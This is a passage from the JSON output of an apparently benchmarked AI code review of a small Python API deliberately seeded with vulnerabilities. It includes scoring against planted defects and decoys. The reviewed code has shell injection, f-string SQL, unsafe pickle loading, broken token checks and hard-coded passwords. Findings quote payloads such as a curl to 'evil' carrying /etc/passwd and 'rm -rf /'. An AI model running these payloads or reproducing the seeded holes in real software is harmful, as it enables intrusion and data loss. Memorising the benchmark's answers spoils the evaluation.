+      "content": " 1 | \"\"\"Settings, read once at import time.\"\"\"\n 2 | \n 3 | import os\n 4 | \n 5 | DATABASE_PATH = os.environ.get(\"DATABASE_PATH\", \"accounts.db\")\n 6 | SECRET_KEY = os.environ.get(\"SECRET_KEY\", \"\")\n 7 | ADMIN_TOKEN = os.environ.get(\"ADMIN_TOKEN\", \"\")\n 8 | \n 9 | # connection to the reporting replica\n10 | DB_USER = \"reporting\"\n11 | DB_PASSWORD = \"Qm7vT2xLp9KzR4wE\"\n12 | REPORTS_DIR = \"/var/reports\"",
+      "symbol": null,
+      "score": 0.0,
+      "signals": {}
+     },
+     {
+      "chunk_id": 8,
+      "path": "app/api/routes.py",
+      "language": null,
+      "chunk_type": "tool:candidate",
+      "start_line": 52,
+      "end_line": 52,
+      "header": "CANDIDATE subprocess with shell=True (command injection)",
+      "content": "CANDIDATE (shell-true, high): subprocess with shell=True (command injection)\napp/api/routes.py:52: subprocess.run(f\"tar czf {config.REPORTS_DIR}/{name}.tgz data/\", shell=True, check=True)",
+      "symbol": null,
+      "score": 0.0,
+      "signals": {}
+     },
+     {
+      "chunk_id": 9,
+      "path": "app/api/auth.py",
+      "language": "python",
+      "chunk_type": "tool:read_file",
+      "start_line": 1,
+      "end_line": 17,
+      "header": "app/api/auth.py:1-17",
+      "content": " 1 | import hmac\n 2 | \n 3 | from fastapi import Header, HTTPException\n 4 | \n 5 | from app import config\n 6 | \n 7 | \n 8 | def require_user(authorization: str = Header(default=\"\")) -> str:\n 9 |     if not authorization.startswith(\"Bearer \"):\n10 |         raise HTTPException(401, \"missing token\")\n11 |     return authorization.removeprefix(\"Bearer \")\n12 | \n13 | \n14 | def require_admin(x_admin_token: str = Header(default=\"\")) -> None:\n15 |     if not config.ADMIN_TOKEN or not hmac.compare_digest(x_admin_token, config.ADMIN_TOKEN):\n16 |         raise HTTPException(403, \"admin only\")",
+      "symbol": null,
+      "score": 0.0,
+      "signals": {}
+     },
+     {
+      "chunk_id": 10,
+      "path": "app/api/auth.py",
+      "language": "python",
+      "chunk_type": "tool:grep",
+      "start_line": 8,
+      "end_line": 14,
+      "header": "grep 'require_admin|require_user' in app/api/auth.py",
+      "content": "8: def require_user(authorization: str = Header(default=\"\")) -> str:\n14: def require_admin(x_admin_token: str = Header(default=\"\")) -> None:",
+      "symbol": null,
+      "score": 0.0,
+      "signals": {}
+     },
+     {
+      "chunk_id": 11,
+      "path": "app/config.py",
+      "language": "python",
+      "chunk_type": "tool:grep",
+      "start_line": 6,
+      "end_line": 6,
+      "header": "grep 'SECRET_KEY' in app/config.py",
+      "content": "6: SECRET_KEY = os.environ.get(\"SECRET_KEY\", \"\")",
+      "symbol": null,
+      "score": 0.0,
+      "signals": {}
+     },
+     {
+      "chunk_id": 12,
+      "path": "app/api/routes.py",
+      "language": "python",
+      "chunk_type": "tool:grep",
+      "start_line": 2,
+      "end_line": 52,
+      "header": "grep 'subprocess' in app/api/routes.py",
+      "content": "2: import subprocess\n16: rev = subprocess.run([\"git\", \"rev-parse\", \"--short\", \"HEAD\"], capture_output=True, text=True)\n52: subprocess.run(f\"tar czf {config.REPORTS_DIR}/{name}.tgz data/\", shell=True, check=True)",
+      "symbol": null,
+      "score": 0.0,
+      "signals": {}
+     },
+     {
+      "chunk_id": 13,
+      "path": "app/config.py",
+      "language": null,
+      "chunk_type": "tool:candidate",
+      "start_line": 11,
+      "end_line": 11,
+      "header": "CANDIDATE Hard-coded secret in `DB_PASSWORD`",
+      "content": "CANDIDATE (hardcoded-secret, high): Hard-coded secret in `DB_PASSWORD`\napp/config.py:11: DB_PASSWORD = \"Qm7\u2026(16 chars)\"",
+      "symbol": null,
+      "score": 0.0,
+      "signals": {}
+     },
+     {
+      "chunk_id": 14,
+      "path": "app/domain/user.py",
+      "language": "python",
+      "chunk_type": "tool:read_file",
+      "start_line": 1,
+      "end_line": 23,
+      "header": "app/domain/user.py:1-23",
+      "content": " 1 | from dataclasses import dataclass\n 2 | \n 3 | from app.db.connection import get_connection\n 4 | \n 5 | \n 6 | @dataclass\n 7 | class User:\n 8 |     id: int\n 9 |     name: str\n10 |     email: str\n11 |     is_admin: bool = False\n12 |     disabled: bool = False\n13 | \n14 |     def to_dict(self) -> dict:\n15 |         return {\"id\": self.id, \"name\": self.name, \"email\": self.email, \"disabled\": self.disabled}\n16 | \n17 |     def save(self) -> None:\n18 |         with get_connection() as conn:\n19 |             conn.execute(\n20 |                 \"UPDATE users SET name = ?, email = ?, disabled = ? WHERE id = ?\",\n21 |                 (self.name, self.email, self.disabled, self.id),\n22 |             )",
+      "symbol": null,
+      "score": 0.0,
+      "signals": {}
+     },
+     {
+      "chunk_id": 15,
+      "path": "app/domain/user.py",
+      "language": null,
+      "chunk_type": "tool:candidate",
+      "start_line": 3,
+      "end_line": 3,
+      "header": "CANDIDATE domain code imports infrastructure code",
+      "content": "CANDIDATE (layer-violation, medium): domain code imports infrastructure code\n`app/domain/user.py` (domain) imports `app/db/connection.py` (infrastructure). The allowed direction is presentation \u2192 application \u2192 infrastructure \u2192 domain.",
+      "symbol": null,
+      "score": 0.0,
+      "signals": {}
+     },
+     {
+      "chunk_id": 16,
+      "path": "app/services/users.py",
+      "language": "python",
+      "chunk_type": "tool:read_file",
+      "start_line": 1,
+      "end_line": 31,
+      "header": "app/services/users.py:1-31",
+      "content": " 1 | from app.domain.user import User\n 2 | \n 3 | \n 4 | def normalise_email(email: str) -> str:\n 5 |     return email.strip().lower()\n 6 | \n 7 | \n 8 | class UserService:\n 9 |     def __init__(self) -> None:\n10 |         from app.repositories.users import UserRepository\n11 | \n12 |         self.repo = UserRepository()\n13 | \n14 |     def get(self, user_id: int) -> User | None:\n15 |         return self.repo.get(user_id)\n16 | \n17 |     def search(self, name: str) -> list[User]:\n18 |         return self.repo.find_by_name(name)\n19 | \n20 |     def register(self, name: str, email: str) -> User:\n21 |         return self.repo.add(name, email)\n22 | \n23 |     def disable(self, user_id: int) -> None:\n24 |         user = self.repo.get(user_id)\n25 |         if user:\n26 |             user.disabled = True\n27 |             user.save()\n28 | \n29 |     def delete(self, user_id: int) -> None:\n30 |         self.repo.delete(user_id)",
+      "symbol": null,
+      "score": 0.0,
+      "signals": {}
+     },
+     {
+      "chunk_id": 17,
+      "path": "app/repositories",
+      "language": null,
+      "chunk_type": "tool:candidate",
+      "start_line": 0,
+      "end_line": 0,
+      "header": "CANDIDATE Dependency cycle between 2 modules",
+      "content": "CANDIDATE (module-cycle, medium): Dependency cycle between 2 modules\nModules in the cycle: app/repositories, app/services\nExample path: app/repositories \u2192 app/services \u2192 app/repositories",
+      "symbol": null,
+      "score": 0.0,
+      "signals": {}
+     },
+     {
+      "chunk_id": 18,
+      "path": "app/repositories/users.py",
+      "language": null,
+      "chunk_type": "tool:candidate",
+      "start_line": 0,
+      "end_line": 0,
+      "header": "CANDIDATE Import cycle between 2 files",
+      "content": "CANDIDATE (file-cycle, medium): Import cycle between 2 files\nImport cycle: app/repositories/users.py \u2192 app/services/users.py \u2192 app/repositories/users.py",
+      "symbol": null,
+      "score": 0.0,
+      "signals": {}
+     },
+     {
+      "chunk_id": 19,
+      "path": "app/repositories/users.py",
+      "language": null,
+      "chunk_type": "tool:candidate",
+      "start_line": 3,
+      "end_line": 3,
+      "header": "CANDIDATE infrastructure code imports application code",
+      "content": "CANDIDATE (layer-violation, medium): infrastructure code imports application code\n`app/repositories/users.py` (infrastructure) imports `app/services/users.py` (application). The allowed direction is presentation \u2192 application \u2192 infrastructure \u2192 domain.",
+      "symbol": null,
+      "score": 0.0,
+      "signals": {}
+     },
+     {
+      "chunk_id": 20,
+      "path": "(candidate)",
+      "language": null,
+      "chunk_type": "tool:candidate",
+      "start_line": 0,
+      "end_line": 0,
+      "header": "CANDIDATE Test coverage proxy",
+      "content": "CANDIDATE (tests, low): Test coverage proxy\n1 test files for 7 code files.",
+      "symbol": null,
+      "score": 0.0,
+      "signals": {}
+     },
+     {
+      "chunk_id": 21,
+      "path": ".",
+      "language": null,
+      "chunk_type": "tool:list_directory",
+      "start_line": 0,
+      "end_line": 0,
+      "header": "tree of .",
+      "content": "README.md\napp/  (7 files)\n  api/  (2 files)\n    auth.py\n    routes.py\n  config.py\n  db/  (1 files)\n    connection.py\n  domain/  (1 files)\n    user.py\n  repositories/  (1 files)\n    users.py\n  services/  (1 files)\n    users.py\npyproject.toml\ntests/  (1 files)\n  test_users.py",
+      "symbol": null,
+      "score": 0.0,
+      "signals": {}
+     },
+     {
+      "chunk_id": 22,
+      "path": "tests/test_users.py",
+      "language": "python",
+      "chunk_type": "tool:read_file",
+      "start_line": 1,
+      "end_line": 12,
+      "header": "tests/test_users.py:1-12",
+      "content": " 1 | from app.services.users import normalise_email\n 2 | \n 3 | TEST_PASSWORD = \"Tr0ub4dor-x9Kq2Lm\"\n 4 | \n 5 | \n 6 | def test_normalise_email():\n 7 |     assert normalise_email(\"  Ann@Example.COM \") == \"ann@example.com\"\n 8 | \n 9 | \n10 | def test_password_fixture_is_long():\n11 |     assert len(TEST_PASSWORD) > 12",
+      "symbol": null,
+      "score": 0.0,
+      "signals": {}
+     }
+    ],
+    "trace": [
+     {
+      "kind": "tool",
+      "role": "architecture",
+      "name": "list_directory",
+      "args": {
+       "path": "app",
+       "depth": 3
+      },
+      "ok": true,
+      "evidence": [
+       5
+      ],
+      "elapsed_ms": 6.9
+     },
+     {
+      "kind": "tool",
+      "role": "architecture",
+      "name": "read_file",
+      "args": {
+       "path": "app/repositories/users.py"
+      },
+      "ok": true,
+      "evidence": [
+       6
+      ],
+      "elapsed_ms": 2.8
+     },
+     {
+      "kind": "tool",
+      "role": "architecture",
+      "name": "read_file",
+      "args": {
+       "path": "app/services/users.py"
+      },
+      "ok": true,
+      "evidence": [
+       7
+      ],
+      "elapsed_ms": 2.8
+     },
+     {
+      "kind": "tool",
+      "role": "architecture",
+      "name": "read_file",
+      "args": {
+       "path": "app/domain/user.py"
+      },
+      "ok": true,
+      "evidence": [
+       8
+      ],
+      "elapsed_ms": 3.8
+     },
+     {
+      "kind": "tool",
+      "role": "architecture",
+      "name": "read_file",
+      "args": {
+       "path": "app/api/routes.py"
+      },
+      "ok": true,
+      "evidence": [
+       9
+      ],
+      "elapsed_ms": 2.0
+     },
+     {
+      "kind": "tool",
+      "role": "architecture",
+      "name": "read_file",
+      "args": {
+       "path": "app/db/connection.py"
+      },
+      "ok": true,
+      "evidence": [
+       10
+      ],
+      "elapsed_ms": 0.9
+     },
+     {
+      "kind": "tool",
+      "role": "architecture",
+      "name": "read_file",
+      "args": {
+       "path": "app/api/auth.py"
+      },
+      "ok": true,
+      "evidence": [
+       11
+      ],
+      "elapsed_ms": 3.6
+     },
+     {
+      "kind": "tool",
+      "role": "architecture",
+      "name": "read_file",
+      "args": {
+       "path": "app/config.py"
+      },
+      "ok": true,
+      "evidence": [
+       12
+      ],
+      "elapsed_ms": 2.6
+     },
+     {
+      "kind": "tool",
+      "role": "security",
+      "name": "read_file",
+      "args": {
+       "path": "app/api/routes.py"
+      },
+      "ok": true,
+      "evidence": [
+       6
+      ],
+      "elapsed_ms": 2.2
+     },
+     {
+      "kind": "tool",
+      "role": "security",
+      "name": "read_file",
+      "args": {
+       "path": "app/config.py"
+      },
+      "ok": true,
+      "evidence": [
+       7
+      ],
+      "elapsed_ms": 1.1
+     },
+     {
+      "kind": "tool",
+      "role": "security",
+      "name": "read_file",
+      "args": {
+       "path": "app/repositories/users.py"
+      },
+      "ok": true,
+      "evidence": [
+       8
+      ],
+      "elapsed_ms": 1.2
+     },
+     {
+      "kind": "tool",
+      "role": "security",
+      "name": "read_file",
+      "args": {
+       "path": "app/api/auth.py"
+      },
+      "ok": true,
+      "evidence": [
+       9
+      ],
+      "elapsed_ms": 3.0
+     },
+     {
+      "kind": "tool",
+      "role": "security",
+      "name": "read_file",
+      "args": {
+       "path": "app/services/users.py"
+      },
+      "ok": true,
+      "evidence": [
+       10
+      ],
+      "elapsed_ms": 3.6
+     },
+     {
+      "kind": "tool",
+      "role": "security",
+      "name": "read_file",
+      "args": {
+       "path": "app/domain/user.py"
+      },
+      "ok": true,
+      "evidence": [
+       11
+      ],
+      "elapsed_ms": 1.9
+     },
+     {
+      "kind": "tool",
+      "role": "security",
+      "name": "read_file",
+      "args": {
+       "path": "app/db/connection.py"
+      },
+      "ok": true,
+      "evidence": [
+       12
+      ],
+      "elapsed_ms": 1.9
+     },
+     {
+      "kind": "tool",
+      "role": "feasibility",
+      "name": "list_directory",
+      "args": {
+       "path": "",
+       "depth": 3
+      },
+      "ok": true,
+      "evidence": [
+       2
+      ],
+      "elapsed_ms": 1.2
+     },
+     {
+      "kind": "tool",
+      "role": "feasibility",
+      "name": "read_file",
+      "args": {
+       "path": "README.md"
+      },
+      "ok": true,
+      "evidence": [
+       3
+      ],
+      "elapsed_ms": 0.9
+     },
+     {
+      "kind": "tool",
+      "role": "feasibility",
+      "name": "read_file",
+      "args": {
+       "path": "app/api/routes.py"
+      },
+      "ok": true,
+      "evidence": [
+       4
+      ],
+      "elapsed_ms": 2.4
+     },
+     {
+      "kind": "tool",
+      "role": "feasibility",
+      "name": "read_file",
+      "args": {
+       "path": "app/api/auth.py"
+      },
+      "ok": true,
+      "evidence": [
+       5
+      ],
+      "elapsed_ms": 8.1
+     },
+     {
+      "kind": "tool",
+      "role": "feasibility",
+      "name": "read_file",
+      "args": {
+       "path": "app/config.py"
+      },
+      "ok": true,
+      "evidence": [
+       6
+      ],
+      "elapsed_ms": 1.0
+     },
+     {
+      "kind": "tool",
+      "role": "feasibility",
+      "name": "read_file",
+      "args": {
+       "path": "app/db/connection.py"
+      },
+      "ok": true,
+      "evidence": [
+       7
+      ],
+      "elapsed_ms": 1.1
+     },
+     {
+      "kind": "tool",
+      "role": "feasibility",
+      "name": "read_file",
+      "args": {
+       "path": "app/domain/user.py"
+      },
+      "ok": true,
+      "evidence": [
+       8
+      ],
+      "elapsed_ms": 1.8
+     },
+     {
+      "kind": "tool",
+      "role": "feasibility",
+      "name": "read_file",
+      "args": {
+       "path": "app/repositories/users.py"
+      },
+      "ok": true,
+      "evidence": [
+       9
+      ],
+      "elapsed_ms": 2.2
+     },
+     {
+      "kind": "tool",
+      "role": "feasibility",
+      "name": "read_file",
+      "args": {
+       "path": "app/services/users.py"
+      },
+      "ok": true,
+      "evidence": [
+       10
+      ],
+      "elapsed_ms": 1.4
+     },
+     {
+      "kind": "tool",
+      "role": "feasibility",
+      "name": "read_file",
+      "args": {
+       "path": "tests/test_users.py"
+      },
+      "ok": true,
+      "evidence": [
+       11
+      ],
+      "elapsed_ms": 1.8
+     },
+     {
+      "kind": "tool",
+      "role": "feasibility",
+      "name": "read_file",
+      "args": {
+       "path": "pyproject.toml"
+      },
+      "ok": true,
+      "evidence": [
+       12
+      ],
+      "elapsed_ms": 1.0
+     },
+     {
+      "kind": "tool",
+      "role": "feasibility",
+      "name": "follow_dependencies",
+      "args": {
+       "node": "app/api/routes.py",
+       "direction": "out",
+       "depth": 2
+      },
+      "ok": true,
+      "evidence": [
+       13
+      ],
+      "elapsed_ms": 35.4
+     },
+     {
+      "kind": "tool",
+      "role": "feasibility",
+      "name": "grep",
+      "args": {
+       "pattern": "pickle"
+      },
+      "ok": true,
+      "evidence": [
+       14
+      ],
+      "elapsed_ms": 16.4
+     },
+     {
+      "kind": "tool",
+      "role": "feasibility",
+      "name": "grep",
+      "args": {
+       "pattern": "subprocess"
+      },
+      "ok": true,
+      "evidence": [
+       15
+      ],
+      "elapsed_ms": 2.5
+     },
+     {
+      "kind": "tool",
+      "role": "feasibility",
+      "name": "grep",
+      "args": {
+       "pattern": "require_admin|require_user"
+      },
+      "ok": true,
+      "evidence": [],
+      "elapsed_ms": 4.2
+     },
+     {
+      "kind": "tool",
+      "role": "feasibility",
+      "name": "grep",
+      "args": {
+       "pattern": "SECRET_KEY"
+      },
+      "ok": true,
+      "evidence": [
+       16
+      ],
+      "elapsed_ms": 2.9
+     },
+     {
+      "kind": "tool",
+      "role": "feasibility",
+      "name": "grep",
+      "args": {
+       "pattern": "require_admin|require_user",
+       "is_regex": true
+      },
+      "ok": true,
+      "evidence": [
+       17,
+       18
+      ],
+      "elapsed_ms": 7.0
+     }
+    ],
+    "warnings": []
+   }
+  },
+  {
+   "score": {
+    "detection_rate": 0.286,
+    "detection_rate_reviewers": 0.286,
+    "detection_rate_static_backfill": 0.0,
+    "detected": {
+     "D3": [
+      "F10:llm"
+     ],
+     "D4": [
+      "F11:llm",
+      "F12:llm"
+     ]
+    },
+    "missed": [
+     "D1",
+     "D2",
+     "D5",
+     "D6",
+     "D7"
+    ],
+    "llm_only_detected": [],
+    "decoy_fp_rate": 0.25,
+    "decoys_flagged": {
+     "X3": [
+      "F14"
+     ]
+    },
+    "findings": 18,
+    "unmatched": 15,
+    "unmatched_rate": 0.833,
+    "unmatched_titles": [
+     "F1 [critical, rule] Arbitrary code execution via pickle.loads of the request body",
+     "F2 [critical, rule] SQL injection via f-string interpolation in UserRepository.find_by_name",
+     "F3 [critical, rule] Command injection via shell=True with user-controlled filename",
+     "F4 [critical, risk] Bearer token is never validated \u2014 all 'protected' routes are unauthenticated",
+     "F5 [critical, risk] Shell injection in the admin report export endpoint",
+     "F6 [high, rule] DELETE /admin/users/{user_id} has no admin dependency",
+     "F7 [high, rule] Plaintext database credentials committed to source",
+     "F8 [high, rule] require_user performs no authentication \u2014 any 'Bearer <anything>' header is accepted",
+     "F9 [high, authentication] require_user never validates the bearer token - authentication bypass",
+     "F13 [medium, testing] Test suite covers almost nothing of the service",
+     "F14 [medium, config] SECRET_KEY and ADMIN_TOKEN silently default to empty strings",
+     "F15 [medium, rule] No input validation on registration; email is only lower-cased",
+     "F16 [low, complexity] Module-level service singleton shared across requests",
+     "F17 [low, operations] User search returns every matching row unpaginated",
+     "F18 [low, other] User.save() silently drops is_admin and does not verify the row was updated"
+    ]
+   },
+   "metrics": {
+    "llm_calls": 19,
+    "prompt_tokens": 72084,
+    "completion_tokens": 10794,
+    "llm_latency_ms": 578372.4,
+    "prepare_ms": 172.3,
+    "synthesize_ms": 10605.2,
+    "elapsed_ms": 246440.5
+   },
+   "output": {
+    "prompt_version": "review-v1",
+    "snapshot_id": 12,
+    "commit_sha": null,
+    "target": {
+     "kind": "snapshot",
+     "title": "Repository review @ working tr",
+     "description": "The whole repository: 10 files, 187 lines, 6 modules (python 7)."
+    },
+    "summary": "This review covered a small Python repository of 10 files across six modules, examining its API routes, authentication layer, repositories, services, domain entities, and configuration. The most urgent problems are five critical injection vulnerabilities \u2014 arbitrary code execution via pickle.loads, SQL injection through f-string interpolation, and shell/command injection in multiple endpoints \u2014 all of which allow untrusted user input to reach dangerous operations directly. Equally alarming is that the authentication system is fundamentally broken: bearer tokens are never validated, meaning every \"protected\" route is effectively open to anyone, and the require_user dependency accepts any token string without checking it. The highest-priority fixes should be eliminating all injection vectors (replacing pickle with safe serialization, using parameterized queries, removing shell=True), then implementing real token validation in the auth layer before anything else ships.",
+    "verdict": "request_changes",
+    "findings": [
+     {
+      "title": "Arbitrary code execution via pickle.loads of the request body",
+      "category": "rule",
+      "severity": "critical",
+      "confidence": "high",
+      "path": "app/api/routes.py",
+      "line": 58,
+      "description": "The `/users/import` endpoint deserializes the raw HTTP request body with `pickle.loads(await request.body())`. Python pickle is not a safe format: a crafted payload can execute arbitrary code on the server during deserialization. There is no type restriction, allow-list or schema validation around the result. The route is guarded only by `require_user`, which does not actually validate the token (see the authentication finding), so this is effectively unauthenticated RCE.",
+      "recommendation": "Replace pickle with a data-only format such as JSON (json.loads) or MessagePack, and validate the parsed structure (list of dicts with expected keys/types). If pickle must be kept, restrict it to trusted internal callers behind a separate network boundary and never accept it from an HTTP body.",
+      "evidence": [
+       1,
+       2,
+       3,
+       4
+      ],
+      "origin": "llm",
+      "candidate": "pickle:app/api/routes.py:58",
+      "rule": "pickle",
+      "reviewers": [
+       "architecture",
+       "feasibility",
+       "security"
+      ],
+      "severity_votes": {
+       "architecture": "critical",
+       "security": "high",
+       "feasibility": "critical"
+      },
+      "conflict": false,
+      "score": 11.0,
+      "id": "F1"
+     },
+     {
+      "title": "SQL injection via f-string interpolation in UserRepository.find_by_name",
+      "category": "rule",
+      "severity": "critical",
+      "confidence": "high",
+      "path": "app/repositories/users.py",
+      "line": 17,
+      "description": "`name` is interpolated directly into the SQL string with an f-string (`WHERE name LIKE '%{name}%'`) and no bound parameters are passed. Any caller-supplied search term (reached from `GET /users?name=` in app/api/routes.py:29-30) becomes part of the executed statement, allowing full read access to the users table and arbitrary statement execution depending on the driver.",
+      "recommendation": "Use a parameterised query: `conn.execute(\"SELECT id, name, email, is_admin, disabled FROM users WHERE name LIKE ?\", (f\"%{name}%\",))`. Also escape/strip `%` and `_` wildcards from user input if exact matching semantics matter.",
+      "evidence": [
+       5,
+       6
+      ],
+      "origin": "llm",
+      "candidate": "sql-fstring:app/repositories/users.py:17",
+      "rule": "sql-fstring",
+      "reviewers": [
+       "architecture",
+       "feasibility",
+       "security"
+      ],
+      "severity_votes": {
+       "architecture": "critical",
+       "security": "high",
+       "feasibility": "high"
+      },
+      "conflict": false,
+      "score": 11.0,
+      "id": "F2"
+     },
+     {
+      "title": "Command injection via shell=True with user-controlled filename",
+      "category": "rule",
+      "severity": "critical",
+      "confidence": "high",
+      "path": "app/api/routes.py",
+      "line": 52,
+      "description": "export_report interpolates the user-supplied `name` query parameter directly into a shell command string and executes it with subprocess.run(..., shell=True). Any caller that passes require_admin can inject arbitrary shell commands (e.g. name=\"x; curl http://evil/$(cat /etc/passwd)\"), giving full remote code execution on the server as the service user.",
+      "recommendation": "Never build shell command strings from user input. Either drop the shell entirely and call tar with an argument list, or use Python's tarfile module to create the archive in REPORTS_DIR. Additionally validate `name` against a strict allowlist (e.g. ^[A-Za-z0-9_-]{1,64}$) before use.",
+      "evidence": [
+       1,
+       7,
+       8
+      ],
+      "origin": "llm",
+      "candidate": "shell-true:app/api/routes.py:52",
+      "rule": "shell-true",
+      "reviewers": [
+       "architecture",
+       "security"
+      ],
+      "severity_votes": {
+       "architecture": "critical",
+       "security": "high"
+      },
+      "conflict": false,
+      "score": 10.5,
+      "id": "F3"
+     },
+     {
+      "title": "Bearer token is never validated \u2014 all 'protected' routes are unauthenticated",
+      "category": "risk",
+      "severity": "critical",
+      "confidence": "high",
+      "path": "app/api/auth.py",
+      "line": 8,
+      "description": "`require_user` only checks that the Authorization header starts with the literal prefix \"Bearer \" and then returns whatever follows it as a string; the token value is never verified against anything. `SECRET_KEY` is defined in config but is not referenced anywhere in the codebase, so there is no signing or verification step at all. Every route guarded by `Depends(require_user)` \u2014 including user registration, listing/searching users and the pickle import endpoint \u2014 can be reached with any arbitrary string after \"Bearer \".",
+      "recommendation": "Implement real token validation: issue signed tokens (HMAC/JWT using SECRET_KEY) and verify signature plus expiry in `require_user`, rejecting invalid tokens with 401. Fail closed when SECRET_KEY is unset instead of accepting requests.",
+      "evidence": [
+       9,
+       10,
+       11
+      ],
+      "origin": "llm",
+      "candidate": null,
+      "rule": null,
+      "reviewers": [
+       "feasibility"
+      ],
+      "severity_votes": {
+       "feasibility": "critical"
+      },
+      "conflict": false,
+      "score": 10.0,
+      "id": "F4"
+     },
+     {
+      "title": "Shell injection in the admin report export endpoint",
+      "category": "risk",
+      "severity": "critical",
+      "confidence": "high",
+      "path": "app/api/routes.py",
+      "line": 52,
+      "description": "`subprocess.run(f\"tar czf {config.REPORTS_DIR}/{name}.tgz data/\", shell=True, check=True)` interpolates a user-supplied `name` into a command string executed by a shell. A value such as `foo; rm -rf /` or `$(curl ...)` results in arbitrary command execution with the service's privileges. The endpoint is admin-guarded, but that guard is itself weak (see authentication finding), and even a valid admin token should not be able to inject shell metacharacters.",
+      "recommendation": "Drop `shell=True`. Call `tar` directly with an argument list (`subprocess.run([\"tar\", \"czf\", os.path.join(REPORTS_DIR, f\"{name}.tgz\"), \"data/\"])`) and validate `name` against a strict allow-list pattern (e.g. `^[A-Za-z0-9_-]{1,64}$`) before use.",
+      "evidence": [
+       12,
+       4
+      ],
+      "origin": "llm",
+      "candidate": null,
+      "rule": null,
+      "reviewers": [
+       "feasibility"
+      ],
+      "severity_votes": {
+       "feasibility": "critical"
+      },
+      "conflict": false,
+      "score": 10.0,
+      "id": "F5"
+     },
+     {
+      "title": "DELETE /admin/users/{user_id} has no admin dependency",
+      "category": "rule",
+      "severity": "high",
+      "confidence": "high",
+      "path": "app/api/routes.py",
+      "line": 44,
+      "description": "`@app.delete(\"/admin/users/{user_id}\")` is the only admin route in the file that carries no `dependencies=[Depends(require_admin)]`. Every other admin operation (`disable`, report export) is guarded. As written, any caller \u2014 including an unauthenticated one, since `require_user` does not validate tokens \u2014 can permanently delete any user record via a single DELETE request.",
+      "recommendation": "Add `dependencies=[Depends(require_admin)]` to the route and add a test asserting that a non-admin request is rejected with 403. Consider making destructive admin routes require an explicit confirmation or audit log entry.",
+      "evidence": [
+       1,
+       9,
+       4
+      ],
+      "origin": "llm",
+      "candidate": null,
+      "rule": null,
+      "reviewers": [
+       "architecture",
+       "feasibility",
+       "security"
+      ],
+      "severity_votes": {
+       "architecture": "high",
+       "security": "high",
+       "feasibility": "high"
+      },
+      "conflict": false,
+      "score": 7.0,
+      "id": "F6"
+     },
+     {
+      "title": "Plaintext database credentials committed to source",
+      "category": "rule",
+      "severity": "high",
+      "confidence": "high",
+      "path": "app/config.py",
+      "line": 11,
+      "description": "`DB_PASSWORD = \"Qm7vT2xLp9KzR4wE\"` is a plaintext credential in the repository, alongside `DB_USER = \"reporting\"` and `REPORTS_DIR`. Nothing in the codebase actually connects to that reporting replica, so this is dead configuration carrying a live secret: it will leak through source history, backups and any image layer. Anyone with read access to the repo can attempt to use the credential against the reporting database.",
+      "recommendation": "Delete the unused constants or move them behind environment variables (`os.environ.get(\"REPORTS_DB_PASSWORD\")`) like DATABASE_PATH/SECRET_KEY. Rotate the exposed password immediately and add a secret-scanning check (e.g. gitleaks) to CI.",
+      "evidence": [
+       7,
+       13
+      ],
+      "origin": "llm",
+      "candidate": "hardcoded-secret:app/config.py:11",
+      "rule": "hardcoded-secret",
+      "reviewers": [
+       "architecture",
+       "feasibility",
+       "security"
+      ],
+      "severity_votes": {
+       "architecture": "high",
+       "security": "high",
+       "feasibility": "high"
+      },
+      "conflict": false,
+      "score": 7.0,
+      "id": "F7"
+     },
+     {
+      "title": "require_user performs no authentication \u2014 any 'Bearer <anything>' header is accepted",
+      "category": "rule",
+      "severity": "high",
+      "confidence": "high",
+      "path": "app/api/auth.py",
+      "line": 8,
+      "description": "`require_user` only checks that the Authorization header starts with `\"Bearer \"` and returns the remainder as a string; it never verifies a signature or expiry. `config.SECRET_KEY` is defined but never used anywhere in the codebase. Every endpoint guarded by `Depends(require_user)` \u2014 including `/users/import`, which unpickles attacker-controlled bytes \u2014 is effectively unauthenticated.",
+      "recommendation": "Verify an HMAC-signed JWT (or session token) using SECRET_KEY with constant-time comparison, reject expired/unsigned tokens with 401, and return the authenticated principal rather than the raw header value. Add a test asserting that a forged or empty token is rejected.",
+      "evidence": [
+       1,
+       9,
+       7
+      ],
+      "origin": "llm",
+      "candidate": null,
+      "rule": null,
+      "reviewers": [
+       "architecture"
+      ],
+      "severity_votes": {
+       "architecture": "high"
+      },
+      "conflict": false,
+      "score": 6.0,
+      "id": "F8"
+     },
+     {
+      "title": "require_user never validates the bearer token - authentication bypass",
+      "category": "authentication",
+      "severity": "high",
+      "confidence": "high",
+      "path": "app/api/auth.py",
+      "line": 8,
+      "description": "require_user only checks that the Authorization header starts with \"Bearer \" and returns the remainder without ever verifying it. Any string (including an empty one) is accepted, so all endpoints guarded by require_user - GET /users/{id}, GET /users, POST /users and POST /users/import - are reachable by unauthenticated callers. This also makes the pickle deserialization endpoint effectively unauthenticated RCE.",
+      "recommendation": "Validate the token: verify a signed JWT (or compare against config.SECRET_KEY with hmac.compare_digest) and reject invalid/expired tokens with 401. Fail closed if SECRET_KEY is unset rather than accepting any token.",
+      "evidence": [
+       9,
+       1
+      ],
+      "origin": "llm",
+      "candidate": null,
+      "rule": null,
+      "reviewers": [
+       "security"
+      ],
+      "severity_votes": {
+       "security": "high"
+      },
+      "conflict": false,
+      "score": 6.0,
+      "id": "F9"
+     },
+     {
+      "title": "Domain entity performs persistence (User.save reaches into app.db)",
+      "category": "layering",
+      "severity": "medium",
+      "confidence": "high",
+      "path": "app/domain/user.py",
+      "line": 3,
+      "description": "`app/domain/user.py` imports `get_connection` from `app/db/connection.py` and executes an UPDATE inside `User.save()`. The domain layer is defined as business types only; it now owns SQL, connection lifecycle and the schema. This makes the domain untestable without a database, couples persistence strategy to business logic, and is the reason `UserService.disable` (services/users.py:23-27) mutates a domain object and lets it write itself.",
+      "recommendation": "Remove `save()` and the db import from the domain. Move persistence into `UserRepository.update(user)` and have `UserService.disable` call `self.repo.update(user)`. Keep the domain free of infrastructure imports.",
+      "evidence": [
+       14,
+       15
+      ],
+      "origin": "llm",
+      "candidate": "layer-violation:app/domain/user.py:app/db/connection.py",
+      "rule": "layer-violation",
+      "reviewers": [
+       "architecture"
+      ],
+      "severity_votes": {
+       "architecture": "medium"
+      },
+      "conflict": false,
+      "score": 3.0,
+      "id": "F10"
+     },
+     {
+      "title": "Circular dependency between repositories and services layers",
+      "category": "cycle",
+      "severity": "medium",
+      "confidence": "high",
+      "path": "app/repositories/users.py",
+      "line": 3,
